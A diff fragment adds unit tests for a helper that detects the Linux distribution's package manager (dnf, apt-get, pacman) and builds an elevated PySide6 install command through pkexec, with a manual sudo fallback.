+        self.assertIn("sudo dnf install -y python3-pyside6", p_fed.manual_cmd)
+
+        # Ubuntu / Debian (apt-get -y)
+        p_deb = detect_os_qt6_plan(
+            os_release={"ID": "ubuntu", "ID_LIKE": "debian", "PRETTY_NAME": "Ubuntu 24.04"},
+            which_fn=lambda c: "/usr/bin/apt-get" if c == "apt-get" else None,
+            platform_str="linux",
+        )
+        self.assertEqual(p_deb.pkg_manager, "apt-get")
+        self.assertTrue(p_deb.needs_root)
+        self.assertIn("apt-get install -y", p_deb.manual_cmd)
+
+        # Arch (pacman --noconfirm)
+        p_arch = detect_os_qt6_plan(
+            os_release={"ID": "arch", "PRETTY_NAME": "Arch Linux"},
+            which_fn=lambda c: "/usr/bin/pacman" if c == "pacman" else None,
+            platform_str="linux",
+        )
+        self.assertEqual(p_arch.pkg_manager, "pacman")
+        self.assertIn("--noconfirm", p_arch.cmd)
+
+        # Elevation via pkexec + graceful fallback without pkexec
+        cmd_pk, err_pk = build_elevated_command(p_fed, which_fn=lambda c: "/usr/bin/pkexec" if c == "pkexec" else None)
+        self.assertEqual(err_pk, "")
+        self.assertIsNotNone(cmd_pk)
+        self.assertEqual(cmd_pk[0], "/usr/bin/pkexec")
+
+        cmd_none, err_none = build_elevated_command(p_fed, which_fn=lambda _c: None)
+        self.assertIsNone(cmd_none)
+        self.assertIn("sudo dnf install -y", err_none)
 
 
 if __name__ == "__main__":
